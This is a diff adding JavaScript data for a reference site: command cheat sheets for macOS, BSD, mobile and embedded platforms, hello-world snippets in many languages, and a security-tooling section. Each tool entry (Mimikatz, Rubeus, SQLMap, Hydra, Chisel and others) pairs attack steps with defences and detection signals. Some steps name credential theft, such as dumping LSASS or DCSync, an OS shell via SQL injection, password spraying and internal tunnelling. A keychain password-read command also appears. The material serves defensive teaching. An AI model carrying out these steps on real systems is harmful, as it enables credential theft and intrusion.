+  ["Network services","List service order.","networksetup -listallnetworkservices","only"],
+  ["Resolver configuration","Current DNS setup.","scutil --dns","only"],
+  ["Flush DNS","Clear the cache.","sudo dscacheutil -flushcache; sudo killall -HUP mDNSResponder","only"],
+  ["Keychain item","Find a stored password.","security find-generic-password -s svc -w","only"],
+  ["Gatekeeper status","Notarisation policy.","spctl --status","only"],
+  ["Code signature","Verify a binary.","codesign -dv --verbose=4 app","only"],
+  ["Screen capture","Silent full screen.","screencapture -x out.png","only"],
+  ["Keep awake","Prevent sleep for 1h.","caffeinate -t 3600","only"],
+  ["Text to speech","Speak a string.","say \"hi\"","only"],
+  ["Run AppleScript","Inline script.","osascript -e 'display dialog \"hi\"'","only"]
+ ]},
+ {t:"BSD",i:[
+  ["FreeBSD package","Install from repo.","pkg install nmap","only"],
+  ["FreeBSD enable service","Persist across boot.","sysrc sshd_enable=YES","only"],
+  ["FreeBSD kernel module","Load at runtime.","kldload pf","only"],
+  ["OpenBSD package","Add from repo.","pkg_add nmap","only"],
+  ["OpenBSD privilege","Do-as-root.","doas pkg_add nmap","only"],
+  ["OpenBSD service","Start via rcctl.","rcctl start sshd","only"],
+  ["pf firewall","Load a ruleset.","pfctl -f /etc/pf.conf","only"],
+  ["Solaris service","List SMF services.","svcs -a","only"],
+  ["Solaris process","Top equivalent.","prstat","only"],
+  ["AIX subsystem","List services.","lssrc -a","only"],
+  ["AIX admin shell","Menu-driven config.","smit","only"]
+ ]},
+ {t:"Languages used here",i:[
+  ["Swift","Apple platforms, optionals and value types.","print(\"hi\")","both","swiftc compiles; Swift also runs on Linux."],
+  ["Objective-C","Message passing over C, legacy Apple code.","NSLog(@\"hi\");","only","Still in older Cocoa frameworks."],
+  ["AppleScript","Application automation and dialogs.","display dialog \"hi\"","only","Only on macOS; bridges via osascript."],
+  ["Zsh","Default interactive shell on macOS.","echo hi","both","Bash-compatible for most purposes."],
+  ["Metal Shading Language","GPU compute and rendering on Apple silicon.","kernel void k(){ }","only","C++14-based, compiled to GPU code."]
+ ]}
+]},
+
+{id:"other",n:"Other platforms",os:"Android · iOS · embedded",lead:"Platforms that are not a desktop shell: mobile, routers, firmware, consoles. Toolchains differ enough to be their own track.",groups:[
+ {t:"Android",i:[
+  ["List devices","Attached targets.","adb devices","only"],
+  ["Remote shell","Device shell.","adb shell","only"],
+  ["Install an APK","From host.","adb install x.apk","only"],
+  ["Pull a file","Device to host.","adb pull /sdcard/f .","only"],
+  ["Push a file","Host to device.","adb push f /sdcard/","only"],
+  ["Stream logs","All buffers, live.","adb logcat","only"],
+  ["Full backup","Including app data.","adb backup -apk -shared -all -f b.ab","only"],
+  ["Package list","Installed packages.","adb shell pm list packages","only"],
+  ["Bootloader","Reboot to fastboot.","adb reboot bootloader","only"],
+  ["Fastboot flash","Write a partition.","fastboot flash boot boot.img","only"]
+ ]},
+ {t:"iOS",i:[
+  ["Device info","Pairing and build data.","ideviceinfo","only"],
+  ["Install IPA","From host.","ideviceinstaller -i x.ipa","only"],
+  ["Syslog stream","Live device log.","idevicesyslog","only"],
+  ["Instrument an app","Frida attach.","frida -U -f com.app -l hook.js","only"],
+  ["Screenshot","Capture the screen.","idevicescreenshot out.png","only"]
+ ]},
+ {t:"Embedded & firmware",i:[
+  ["BusyBox applet","Stripped-down coreutils.","busybox ls -la","only"],
+  ["U-Boot environment","Print boot variables.","fw_printenv","only"],
+  ["Firmware extraction","Carve embedded filesystems.","binwalk -e fw.bin","both"],
+  ["Flash a target","OpenOCD programmer.","openocd -f board.cfg -c \"program fw.bin\"","both"],
+  ["ESP32 flash","Write an image.","esptool.py write_flash 0x0 fw.bin","both"],
+  ["Serial console","115200 baud session.","screen /dev/ttyUSB0 115200","both"],
+  ["Chip identification","Read the ID.","esptool.py chip_id","both"],
+  ["ChromeOS shell","Developer shell.","crosh","only"],
+  ["ChromeOS root","Chronos user context.","sudo -u chronos bash","only"]
+ ]},
+ {t:"Languages used here",i:[
+  ["Kotlin","Android's preferred language, null-safe.","fun main(){ println(\"hi\") }","both","Compiles to JVM bytecode and native."],
+  ["Java","Android's original language, still everywhere.","class M { public static void main(String[] a){ System.out.println(\"hi\"); } }","both","Same runtime on desktop."],
+  ["Dart","Flutter, cross-platform mobile UI.","void main(){ print('hi'); }","both","Compiles to native or JS."],
+  ["HolyC","TempleOS dialect with a built-in JIT.","\"hi\\n\";","only","Runs in ring 0; no memory protection."],
+  ["Verilog","RTL for FPGAs and ASICs.","module m; initial $display(\"hi\"); endmodule","both","Simulated with iverilog."],
+  ["VHDL","Strongly typed RTL alternative.","entity m is end; architecture a of m is begin end;","both","Verbose, common in defence and aerospace."]
+ ]}
+]},
+
+{id:"cross",n:"Cross-platform languages",os:"Runs everywhere",lead:"These behave the same on Linux, Windows and macOS, so they live here once rather than being repeated three times.",groups:[
+ {t:"General purpose",i:[
+  ["Python","Readable general purpose; the default scripting choice.","print(\"hi\")","both","Present by default on most Linux; python.org installer elsewhere."],
+  ["JavaScript","Browser language, also Node on the server.","console.log(\"hi\");","both","Same syntax, different host APIs."],
+  ["TypeScript","JavaScript with erased static types.","const s: string = \"hi\"; console.log(s);","both","Compiles down to plain JavaScript."],
+  ["Ruby","Expressive OO with blocks.","puts \"hi\"","both","rbenv or ruby-build for versions."],
+  ["PHP","Server-rendered web, large legacy surface.","<?php echo \"hi\"; ?>","both","Ships with most LAMP stacks."],
+  ["Go","Static binaries, goroutines, fast builds.","package main\nimport \"fmt\"\nfunc main(){ fmt.Println(\"hi\") }","both","GOOS and GOARCH select the target."],
+  ["Rust","Memory safety without a collector.","fn main(){ println!(\"hi\"); }","both","cargo build --target for cross builds."],
+  ["Java","Portable bytecode, enormous ecosystem.","class M { public static void main(String[] a){ System.out.println(\"hi\"); } }","both","Same jar runs anywhere with a JVM."],
+  ["Kotlin","Concise JVM language with null safety.","fun main(){ println(\"hi\") }","both","Also compiles to native."],
+  ["Scala","Functional and OO on the JVM.","@main def run() = println(\"hi\")","both","Heavy compile times."],
+  ["C#","Modern OO with LINQ and async.","Console.WriteLine(\"hi\");","both","dotnet CLI is cross-platform."],
+  ["Dart","Client-optimised, Flutter's language.","void main(){ print('hi'); }","both","AOT for release, JIT for development."],
+  ["Julia","Numerical work with dynamic syntax.","println(\"hi\")","both","JIT-compiled, fast at scale."],
+  ["Elixir","BEAM concurrency and fault tolerance.","IO.puts \"hi\"","both","Runs on the Erlang VM."],
+  ["Haskell","Purity, laziness, types as proofs.","main = putStrLn \"hi\"","both","GHC compiles for all three platforms."]
+ ]},
+ {t:"Systems & low level",i:[
+  ["C","Manual memory, portable ABI.","#include <stdio.h>\nint main(void){ puts(\"hi\"); return 0; }","both","gcc, clang or MSVC depending on platform."],
+  ["C++","Classes, templates, RAII.","#include <iostream>\nint main(){ std::cout << \"hi\\n\"; }","both","Same compilers as C."],
+  ["Zig","C-level control with comptime.","const std = @import(\"std\");\npub fn main() void { std.debug.print(\"hi\\n\", .{}); }","both","Ships its own cross-compilation toolchain."],
+  ["Nim","Python-like syntax compiling to C.","echo \"hi\"","both","Readable, but a small ecosystem."],
+  ["Odin","Data-oriented, explicit allocations.","package main\nimport \"core:fmt\"\nmain :: proc(){ fmt.println(\"hi\") }","both","No hidden control flow."],
+  ["WebAssembly","Portable bytecode for browser and edge.","(module (func (export \"f\") (result i32) i32.const 1))","both","Text format compiles to binary."],
+  ["Solidity","EVM smart contracts.","pragma solidity ^0.8.0;\ncontract C { function f() public pure returns (string memory){ return \"hi\"; } }","both","Deployed to a chain, not an OS."]
+ ]},
+ {t:"Data, markup & config",i:[
+  ["SQL","Declarative relational queries.","SELECT 'hi' AS g;","both","Dialects diverge; core syntax is standard."],
+  ["GraphQL","Typed query language, one endpoint.","query { user(id: 1) { name } }","both","Schema-first, introspectable."],
+  ["HTML","Document structure and semantics.","<p>hi</p>","both","Parsed by every browser."],
+  ["CSS","Presentation and layout.","p { color: #1d4ed8; }","both","Cascade and specificity govern it."],
+  ["JSON","Strict key-value interchange.","{ \"g\": \"hi\" }","both","No comments, no trailing commas."],
+  ["YAML","Indented config with anchors.","g: hi","both","Indentation is significant; tabs break it."],
+  ["TOML","INI-like with typed values.","g = \"hi\"","both","Preferred for Cargo and pyproject."],
+  ["XML","Tagged structure with schemas.","<g>hi</g>","both","Verbose but strongly validated."],
+  ["Markdown","Plain-text formatting.","# hi","both","Renders to HTML in most viewers."],
+  ["LaTeX","Typesetting with macros.","\\documentclass{article}\\begin{document}hi\\end{document}","both","pdflatex or tectonic to build."],
+  ["HCL","Terraform infrastructure definitions.","resource \"null_resource\" \"x\" {}","both","Applied with terraform plan."],
+  ["Dockerfile","Layered image build.","FROM alpine\nCMD [\"echo\",\"hi\"]","both","Docker runs identically on all three."],
+  ["Regex","Pattern matching algebra.","^hi\\b","both","PCRE differs from RE2 in edge cases."]
+ ]}
+]},
+
+{id:"esoteric",n:"Esoteric languages",os:"Deliberately odd",lead:"Not useful, but they teach parsing and stack machines better than any tutorial. All run through interpreters.",groups:[
+ {t:"Turing tarpits",i:[
+  ["Brainfuck","Eight instructions over a tape and pointer.","++++++++[>++++++++<-]>+.","both","Every character is significant; no comments."],
+  ["Malbolge","Self-modifying and hostile by design.","(=<`#9]~6ZY32Vx/4Rs+0No-&Jk)\"Fh}|Bcy?`=*z]Kw%oG4UUS0/@-ejc(:'8dc","both","Programs are usually generated, not written."],
+  ["Whitespace","Only space, tab and newline matter.","(spaces and tabs only)","both","Looks like blank lines to every editor."],
+  ["INTERCAL","PLEASE and the COMEFROM statement.","PLEASE DO ,1 <- #3","both","Politeness affects compilation warnings."],
+  ["Befunge","Two-dimensional grid; the pointer moves in any direction.","\"hi\",,,,,@","both","Programs are written as maps."],
+  ["Unlambda","Pure combinatory logic, no variables.","`ci`k`.i","both","Everything is function application."]
+ ]},
+ {t:"Joke & themed",i:[
+  ["LOLCODE","Internet-meme grammar.","HAI 1.2\nVISIBLE \"hi\"\nKTHXBYE","both","Syntax is fixed English-ish phrases."],
+  ["Ook!","Brainfuck renamed to orangutan calls.","Ook. Ook? Ook. Ook. Ook!","both","Three tokens, two of them punctuation."],
+  ["Chef","Programs are recipes with ingredients and steps.","Hi, world.","both","Dry measures drive arithmetic."],
+  ["Shakespeare","Programs are plays with acts and characters.","Act I: Hamlet:\nSpeak your mind.","both","Characters' values drive the stack."],
+  ["Piet","Programs are abstract colour blocks.","(image-based)","both","Flow follows hue and lightness deltas."]
+ ]},
+ {t:"Historical & niche",i:[
+  ["APL","Right-to-left glyph arrays.","'hi'","both","Whole-array operations, no loops."],
+  ["Forth","Stack machine with colon definitions.",": hi .\" hi\" ;","both","Used in firmware and boot loaders."],
+  ["Prolog","Facts and rules with unification.","greet :- write('hi'), nl.","both","Backtracking search, not sequential flow."],
+  ["COBOL","Business records in fixed columns.","DISPLAY 'hi'.","both","Still runs core banking."],
+  ["Pascal","Structured teaching language.","begin writeln('hi') end.","both","Free Pascal for a modern compiler."],
+  ["PostScript","Stack-based page description.","/Helvetica findfont 12 scalefont setfont 72 72 moveto (hi) show","both","What printers actually consume."]
+ ]}
+]},
+
+{id:"tools",n:"Security tooling",os:"Offence and defence",lead:"Each entry splits defence by platform: a Windows column and a Linux column, because the controls are genuinely different.",disc:true,groups:[
+ {t:"Discovery",i:[
+  {n:"Nmap",tag:"Port scanner and service fingerprinter.",plat:"Cross",diff:"Medium",
+   origin:"Gordon Lyon, writing as Fyodor, published Nmap in 1997 alongside a Phrack article. It is still the first command of most engagements.",
+   how:"It crafts raw packets to find open ports, then probes responses for service, version and OS. NSE runs Lua scripts for deeper work.",
+   attack:["Scan all ports, then fingerprint with -sV","Run NSE vuln categories","Feed results into exploitation"],
+   win:["Allowlist ports per server role in the firewall","Disable SMB and RDP where unused","Keep banners minimal"],
+   lin:["Drop everything outside the role allowlist with nftables","Rate-limit new connections","Strip version strings from responses"],
+   det:["SYN across a wide port range in seconds","Half-open connections with no follow-through"],
+   ctl:"Per-role firewall ACL plus a new-connection rate limit."},
+  {n:"Masscan",tag:"Internet-scale scanner on its own TCP stack.",plat:"Cross",diff:"Medium",
+   origin:"Robert Graham released Masscan in 2013 with a user-space stack fast enough to sweep IPv4 in minutes.",
+   how:"It bypasses the kernel and sends packets directly at hundreds of thousands per second.",
+   attack:["Sweep a /16 for one port","Feed hits to Nmap","Locate the single exposed admin service"],
+   win:["Edge rate limits beat per-host rules","Block scanner ranges if noise dominates"],
+   lin:["Anycast or CDN in front of public services","Drop traffic to unassigned addresses"],
+   det:["Uniform packet sizes at machine speed","Single-port fan-out across many addresses"],
+   ctl:"Front public services with a CDN so sweeps hit cache."},
+  {n:"NetExec",tag:"SMB and AD swiss knife, the CrackMapExec successor.",plat:"Cross",diff:"Medium",
+   origin:"CrackMapExec dominated SMB spraying from 2015; NetExec forked in 2023 and absorbed the community.",
+   how:"It authenticates across SMB, WinRM, LDAP and MSSQL at scale and reports shares, sessions and module output.",
+   attack:["Spray one credential across a subnet","Enumerate shares and logged-on users","Run GPP and LAPS modules"],
+   win:["LAPS for unique local admin passwords","Require SMB signing","Restrict SMB to required hosts"],
+   lin:["Samba signing and restrict shares","Disable SMBv1 on the file server","Least privilege on share ACLs"],
+   det:["4624 type 3 bursts from one source","Scattered successes after 4625"],
+   ctl:"LAPS on Windows; per-share ACLs and signing on Samba."},
+  {n:"SNMPwalk",tag:"Dumps a management tree, often unauthenticated.",plat:"Cross",diff:"Low",
+   origin:"Net-SNMP traces to late-1980s CMU work; v1 and v2c shipped with a default community string of public.",
+   how:"It requests every OID in a subtree, returning interfaces, ARP tables and routes in cleartext.",
+   attack:["Guess public, private, cisco","Walk for interface and ARP data","Pivot to what it reveals"],
+   win:["SNMPv3 authPriv","Restrict UDP 161 to management hosts","Remove the SNMP service if unused"],
+   lin:["SNMPv3 authPriv in snmpd.conf","Bind to the management interface","Firewall UDP 161"],
+   det:["Bulk GETNEXT from one host","Community string guessing"],
+   ctl:"SNMPv3 with a read-only view and an interface ACL."},
+  {n:"Amass",tag:"Subdomain enumeration and surface mapping.",plat:"Cross",diff:"Medium",
+   origin:"Jeff Foley released OWASP Amass in 2018 to correlate dozens of passive DNS sources into one graph.",
+   how:"It queries certificate transparency, passive DNS and WHOIS, resolves results and builds a host graph.",
+   attack:["Passive enum against the apex domain","Resolve to live hosts","Diff runs for new infrastructure"],
+   win:["Canonical DNS inventory with alerts on unknown names","Wildcard DNS hides the map"],
+   lin:["Zone file published to a monitor, diffed nightly","Retire stale records"],
+   det:["Resolver bursts for odd subdomains","Passive DNS queries against your zone"],
+   ctl:"Nightly zone diff against the asset register."}
+ ]},
+ {t:"Web",i:[
+  {n:"Burp Suite",tag:"Intercepting proxy and manual testing platform.",plat:"Cross",diff:"Medium",
+   origin:"Dafydd Stuttard released Burp in 2003 as a small Java proxy; PortSwigger grew it into the standard platform.",
+   how:"It sits between browser and server so requests can be paused, edited and replayed; Repeater iterates and Collaborator catches callbacks.",
+   attack:["Intercept and tamper requests","Repeater for logic and auth bypass","Collaborator for blind SSRF"],
+   win:["Server-side validation for everything the client checks","Do not trust hidden fields","IIS: request filtering and strict CORS"],
+   lin:["Validate server-side in the app layer","nginx: strict CORS and body limits","Never trust client-supplied price or role"],
+   det:["Odd header ordering","Repeated near-identical requests","Collaborator DNS callbacks in egress"],
+   ctl:"Tuned WAF plus DAST on every pull request."},
+  {n:"SQLMap",tag:"Automates SQL injection discovery and exploitation.",plat:"Cross",diff:"Medium",
+   origin:"Bernardo Damele and Miroslav Stampar released it in 2006; two decades of signature work followed.",
+   how:"It tests parameters with boolean, time, error and union techniques, then extracts schemas, data and often an OS shell.",
+   attack:["Point at a parameter or saved request","Enumerate and dump tables","Escalate with --os-shell"],
+   win:["Parameterised queries via SqlClient","Least-privilege SQL logins","Suppress detailed errors; disable xp_cmdshell"],
+   lin:["Prepared statements in the ORM","Separate DB user per app, no FILE grant","Disable LOAD_FILE and FILE privileges"],
+   det:["Quote and comment payloads in logs","Inflated response times from sleep","Union SELECT patterns"],
+   ctl:"Prepared statements enforced by the data layer."},
+  {n:"ffuf",tag:"Fast fuzzer for paths, parameters and vhosts.",plat:"Cross",diff:"Low",
+   origin:"João Pereira released ffuf in 2018 as a Go replacement for slower Python fuzzers.",
+   how:"It substitutes FUZZ with wordlist entries and filters responses by code, size or words to find outliers.",
+   attack:["Brute force directories","Fuzz Host headers for vhosts","Fuzz parameters from JavaScript"],
+   win:["Custom 404 page so size filters cannot isolate","Rate-limit discovery","Auth on admin paths"],
+   lin:["Uniform error pages","nginx limit_req on discovery paths","Require auth, not obscurity"],
+   det:["Bursts of 404s at steady timing","Wordlist-like path patterns","Unusual Host values"],
+   ctl:"Edge rate limiting with a per-IP request budget."},
+  {n:"Nuclei",tag:"Template-driven scanner with community checks.",plat:"Cross",diff:"Low",
+   origin:"ProjectDiscovery released Nuclei in 2020; YAML templates let the community outpace vendor signatures.",
+   how:"It reads templates describing a request and matcher, then runs them in parallel against targets.",
+   attack:["Scan with critical and high templates","Target a new CVE by tag","Chain after httpx"],
+   win:["Patch cadence beats scanning","Remove default credentials and sample apps"],
+   lin:["Monthly self-scan against the estate","Delete default vhosts and test pages"],
+   det:["Signature-like requests matching public templates","Bursts across many paths"],
+   ctl:"Patch SLA of seven days for anything with a public exploit."},
+  {n:"WPScan",tag:"WordPress vulnerability and user enumeration.",plat:"Cross",diff:"Low",
+   origin:"Maintained by WPScan, acquired by Automattic in 2021, with a CVE database for core, plugins and themes.",
+   how:"It fingerprints the version, enumerates plugins and users, and cross-references CVEs.",
+   attack:["Fingerprint core version","Enumerate plugins and users","Match plugin CVEs"],
+   win:["Managed updates","Delete unused plugins","Disable user enumeration"],
+   lin:["Automatic core and plugin updates","Block xmlrpc.php if unused","Rate-limit wp-login"],
+   det:["/wp-json/wp/v2/users requests","Plugin asset probing"],
+   ctl:"Staged updates with a quarterly plugin inventory."}
+ ]},
+ {t:"Credentials",i:[
+  {n:"Hydra",tag:"Parallel online password guessing.",plat:"Cross",diff:"Low",
+   origin:"Van Hauser of THC released Hydra around 2000; it remains the standard online brute forcer.",
+   how:"It opens many parallel connections, one credential pair each, watching protocol success signals.",
+   attack:["Enumerate the target service","Small list first, then rockyou","Spray one password to dodge lockout"],
+   win:["Account lockout threshold tuned to usage","MFA on RDP and WinRM","Block after repeated failures"],
+   lin:["fail2ban on sshd","Key-only SSH authentication","MFA on remote entry"],
+   det:["4625 bursts followed by 4624","Sequential connections from one IP","Auth log failure clusters"],
+   ctl:"fail2ban, ten failures in five minutes."},
+  {n:"Hashcat",tag:"GPU-accelerated offline cracker.",plat:"Cross",diff:"Medium",
+   origin:"Jens Steube released hashcat in 2009, then oclHashcat; now maintained by Team Hashcat.",
+   how:"Rule, mask and combinator attacks run on GPUs at billions of candidates per second.",
+   attack:["Identify the hash type","Pick a mode and strategy","Run rules against a wordlist"],
+   win:["Use bcrypt or Argon2 in .NET apps","Long passphrases over complexity","Unique salt plus pepper"],
+   lin:["Argon2id in PAM via libpam-argon2","Ban breached passwords at reset","Rotate on suspected compromise"],
+   det:["Offline tool; detection comes from the hash capture event"],
+   ctl:"Argon2id at roughly 250 ms per verification."},
+  {n:"Responder",tag:"LLMNR and NBT-NS poisoner capturing NetNTLM.",plat:"Win",diff:"Low",
+   origin:"Laurent Gaffié released Responder in 2012 after showing how trivially Windows name resolution could be hijacked.",
+   how:"It answers failed broadcast lookups, and clients hand over a NetNTLMv2 response to crack or relay.",
+   attack:["Run on the internal segment","Wait for mistyped shares","Crack offline or relay live"],
+   win:["GPO: disable LLMNR and NBT-NS","Require SMB signing","Disable WPAD unless proxied"],
+   lin:["nsswitch: disable mdns resolution","samba signing required","Disable avahi where unused"],
+   det:["4624 with NTLM and odd workstation names","Name answers from unexpected hosts"],
+   ctl:"EnableMulticast off by GPO; signing required on every SMB host."},
+  {n:"Kerbrute",tag:"Kerberos enumeration and password spraying.",plat:"Win",diff:"Low",
+   origin:"Ronnie Flathers released it in 2018 to exploit pre-auth errors that leak account existence without logon events.",
+   how:"An AS-REP request distinguishes unknown principals from valid ones; spraying then tests one password widely.",
+   attack:["Enumerate valid users","Spray a seasonal password","Sort AS-REP roastable accounts"],
+   win:["Long passphrases","Monitor 4768 volume per source","Require pre-auth on all accounts"],
+   lin:["samba KDC: monitor AS-REQ volume","Long passphrases for domain accounts","Pre-auth required"],
+   det:["4768 without a following 4769","Many distinct principals from one address"],
+   ctl:"Alert above fifty distinct principals per address in ten minutes."},
+  {n:"Mimikatz",tag:"Credential extraction from Windows memory.",plat:"Win",diff:"Medium",
+   origin:"Benjamin Delpy released Mimikatz in 2007 and has maintained it since, driving most of what is known about Windows credential storage.",
+   how:"It reads LSASS memory for plaintext and hashes, and can perform DCSync, pass-the-hash and golden ticket creation.",
+   attack:["sekurlsa::logonpasswords for memory creds","lsadump::dcsync for krbtgt","Pass-the-hash onward"],
+   win:["Enable Credential Guard","Protected Users for admins","Disable WDigest plaintext caching","LSA protection (RunAsPPL)"],
+   lin:["Samba AD: restrict DRS rights","Rotate krbtgt twice after compromise","Unique local admin passwords"],
+   det:["LSASS handle opens by non-system processes","Event 4624 with NTLM from a workstation","DRSUAPI from non-DC hosts"],
+   ctl:"Credential Guard plus LSA protection, enforced by GPO."}
+ ]},
+ {t:"Active Directory",i:[
+  {n:"BloodHound",tag:"Graphs AD relationships to find paths to Domain Admin.",plat:"Win",diff:"Medium",
+   origin:"Andy Robbins, Rohan Vazarkar and Will Schroeder released it at DEF CON 24 in 2016, reframing AD paths as a graph problem.",
+   how:"Collectors gather users, groups, sessions, ACLs and delegation into Neo4j; queries return shortest paths to DA.",
+   attack:["Collect with SharpHound","Query shortest path to DA","Abuse the edge, then chain to DCSync"],
+   win:["Reduce privileged session sprawl","Clean stale ACLs and deep nesting","Tier 0 separation with admin workstations"],
+   lin:["Samba AD: audit ACL inheritance","Limit admin sessions on member servers","Tier model across the domain"],
+   det:["LDAP enumeration volume","Collector user agents and ZIP drops"],
+   ctl:"Quarterly path review, each finding assigned an owner."},
+  {n:"Impacket",tag:"Python library for Windows protocols.",plat:"Cross",diff:"High",
+   origin:"Core Security began Impacket in the early 2000s; Fortra maintains it and much tooling builds on it.",
+   how:"It implements SMB, MS-RPC, Kerberos, LDAP and DCOM; secretsdump and wmiexec turn those into theft and execution.",
+   attack:["Dump secrets with secretsdump","Execute with wmiexec or psexec","Relay with ntlmrelayx"],
+   win:["Disable SMBv1 and require signing","Restrict admin share access","Limit DRS replication rights"],
+   lin:["Samba signing and SMB3 minimum","Restrict admin shares in smb.conf","Audit DRS rights"],
+   det:["4624 type 3 with NTLM from unusual hosts","7045 service creation","DRSUAPI from non-DC hosts"],
+   ctl:"SMB signing and EPA by GPO, alerting on non-DC replication."},
+  {n:"Certipy",tag:"AD CS enumeration and certificate abuse.",plat:"Win",diff:"High",
+   origin:"Oliver Lyak released it in 2021 after the ESC1 to ESC8 template flaws became a reliable escalation path.",
+   how:"It enumerates CAs and templates, then requests certificates with enrolment-agent EKUs to impersonate admins.",
+   attack:["Find vulnerable templates","Request a certificate as an admin","Authenticate via PKINIT"],
+   win:["Remove Enrollee Supplies Subject","Manager approval on sensitive templates","EPA and HTTPS on the CA web service"],
+   lin:["Same template rules if the CA is Dogtag or Samba","Strong certificate mapping","Restrict enrolment permissions"],
+   det:["Certificate requests for privileged accounts","4886 and 4887 events on the CA"],
+   ctl:"Template review with a written justification per template."},
+  {n:"Rubeus",tag:"C# Kerberos abuse toolkit.",plat:"Win",diff:"High",
+   origin:"HarmJ0y released Rubeus in 2018 as a .NET rewrite of Kekeo, running entirely in memory.",
+   how:"It requests, forges and manipulates tickets: kerberoast, asreproast, S4U, pass-the-ticket and golden tickets.",
+   attack:["Kerberoast service accounts","AS-REP roast accounts without pre-auth","Forge a golden ticket"],
+   win:["Long random service account passwords","gMSA for services","AES-only Kerberos","Rotate krbtgt twice"],
+   lin:["Long passwords on Samba service principals","AES-only enctypes in krb5.conf","krbtgt rotation after compromise"],
+   det:["4769 with RC4 on modern accounts","4768 for accounts that should need pre-auth"],
+   ctl:"gMSA everywhere and AES-only Kerberos policy."},
+  {n:"PowerView",tag:"PowerShell AD enumeration from a joined shell.",plat:"Win",diff:"Medium",
+   origin:"Will Schroeder released PowerView in 2014 as part of PowerSploit, making LDAP enumeration readable in one session.",
+   how:"It wraps LDAP and .NET calls to list users, groups, ACLs, sessions and delegation.",
+   attack:["Enumerate users and groups","Inspect ACLs on high-value objects","Find where admins are logged on"],
+   win:["Constrained language mode","Script block and module logging","AMSI enabled everywhere"],
+   lin:["pwsh logging to a central collector","Script block logging equivalent","Restrict pwsh for non-admins"],
+   det:["4104 script block logging showing function names","LDAP query volume"],
+   ctl:"Script block logging shipped to a central collector."}
+ ]},
+ {t:"Privilege escalation",i:[
+  {n:"LinPEAS",tag:"Automated Linux enumeration.",plat:"Lin",diff:"Low",
+   origin:"Carlos Polop released PEASS in 2019; LinPEAS became the default first move on a Linux host.",
+   how:"It hunts SUID binaries, capabilities, cron, writable paths and credentials, highlighting the best findings.",
+   attack:["Run LinPEAS","Work the red findings top down","Match binaries against GTFOBins"],
+   win:["N/A — Linux only"],
+   lin:["Remove unnecessary SUID bits","Least privilege on service accounts","No credentials in files","Cron scripts root-owned and non-writable"],
+   det:["A burst of enumeration subprocesses","Reads across /etc and home directories"],
+   ctl:"SUID allowlist enforced by configuration management."},
+  {n:"WinPEAS",tag:"Windows enumeration of tokens and ACLs.",plat:"Win",diff:"Low",
+   origin:"Same PEASS project, covering Windows-specific misconfigurations from 2019.",
+   how:"It checks privileges, unquoted paths, service ACLs, AlwaysInstallElevated and stored credentials.",
+   attack:["Run WinPEAS","Confirm the privilege required","Abuse the service path or token"],
+   win:["Service ACL hardening","Fix unquoted service paths","No stored credentials","Disable AlwaysInstallElevated"],
+   lin:["N/A — Windows only"],
+   det:["Long enumeration bursts from a single process"],
+   ctl:"accesschk across all services in the build pipeline."},
+  {n:"GTFOBins",tag:"Binaries that break out of restricted shells.",plat:"Lin",diff:"Low",
+   origin:"Community-maintained since 2018, documenting shell escapes in ordinary Unix binaries.",
+   how:"Each entry lists the technique per capability; find a sudo or SUID binary and run the documented line.",
+   attack:["Get sudo -l or a SUID list","Look up each binary","Run the escape"],
+   win:["N/A — see LOLBAS for the Windows equivalent"],
+   lin:["Never grant sudo on binaries with escapes","Name exact subcommands in sudoers","Prefer purpose-built wrappers"],
+   det:["sudo logging in auth.log","Odd child processes from pagers and editors"],
+   ctl:"sudoers rules naming exact subcommands, not bare binaries."},
+  {n:"pspy",tag:"Watches process execution without root.",plat:"Lin",diff:"Low",
+   origin:"Dominic Breuker released pspy in 2018 to expose cron and systemd activity where auditd cannot be installed.",
+   how:"It polls /proc for new PIDs and prints command lines and UIDs.",
+   attack:["Run pspy and wait","Spot a root job using a writable script","Modify it and wait for the next run"],
+   win:["N/A — Windows uses Process Monitor instead"],
+   lin:["Root-owned non-writable cron scripts","Full paths and no wildcards in cron","Directory permissions 755"],
+   det:["Frequent /proc reads by an unknown process","Writable script in a root cron path"],
+   ctl:"Configuration management owning every cron file."}
+ ]},
+ {t:"Network & wireless",i:[
+  {n:"Wireshark",tag:"Packet capture and protocol analysis.",plat:"Cross",diff:"Low",
+   origin:"Gerald Combs released Ethereal in 1998 and renamed it Wireshark in 2006.",
+   how:"It captures frames, decodes each layer and reassembles streams for reading.",
+   attack:["Capture on a mirror port","Follow streams for cleartext credentials","Extract files and certificates"],
+   win:["Require TLS 1.2 minimum","HSTS on all web properties","No cleartext SMB or FTP"],
+   lin:["TLS 1.3 with HSTS preload","Disable telnet and FTP daemons","SSH only, no rsh"],
+   det:["Promiscuous interface visible in the MAC table","Capture spikes on management links"],
+   ctl:"TAP or mirror feeding an IDS rather than a laptop."},
+  {n:"Bettercap",tag:"MITM framework for ARP, DNS and HTTP.",plat:"Cross",diff:"Medium",
+   origin:"Simone Margaritelli rewrote Ettercap's concepts in Go and released Bettercap in 2015.",
+   how:"It spoofs ARP to sit between hosts, then proxies HTTP, rewrites DNS and injects through caplets.",
+   attack:["arp.spoof on the segment","Enable HTTP and DNS proxies","Sniff credentials and cookies"],
+   win:["Enable Dynamic ARP Inspection on switches","HSTS preload","Certificate pinning in clients"],
+   lin:["DAI and DHCP snooping","arptables static entries on servers","HTTPS-only with pinning"],
+   det:["Duplicate MAC for the gateway","Gratuitous ARP storms"],
+   ctl:"DAI plus DHCP snooping on every access port."},
+  {n:"Aircrack-ng",tag:"Capture, injection and WPA cracking suite.",plat:"Cross",diff:"Medium",
+   origin:"Christophe Devine wrote aircrack in 2004; aircrack-ng packaged the toolset in 2006.",
+   how:"Monitor mode, handshake capture, deauth and offline dictionary cracking.",
+   attack:["Monitor mode and survey","Capture the handshake","Deauth to force reconnect","Crack offline"],
+   win:["WPA3-SAE where supported","Long random passphrase","Disable WPS"],
+   lin:["WPA3 with protected management frames","20-character generated passphrase","WPS off at the controller"],
+   det:["Deauth frames in monitor mode","Client reconnect bursts"],
+   ctl:"WPA3-SAE and PMF required."},
+  {n:"Chisel",tag:"HTTP tunnel carrying TCP over WebSocket.",plat:"Cross",diff:"Medium",
+   origin:"Jaime Pillora released Chisel in 2016 to tunnel through restrictive proxies without SSH.",
+   how:"A server outside and a client inside open a WebSocket, multiplexing SOCKS or port forwards over HTTPS.",
+   attack:["Server on an internet host","Run the client on the target","Open SOCKS into the internal network"],
+   win:["TLS inspection at the proxy","Alert on long-lived WebSockets to unknown hosts","Restrict outbound 443 to a proxy"],
+   lin:["Egress through a logging forward proxy","Alert on long-lived outbound TLS","Block direct-to-IP TLS"],
+   det:["Persistent WebSocket to one external IP","High internal port fan-out from one host"],
+   ctl:"Default-deny egress with an allowlisted proxy."}
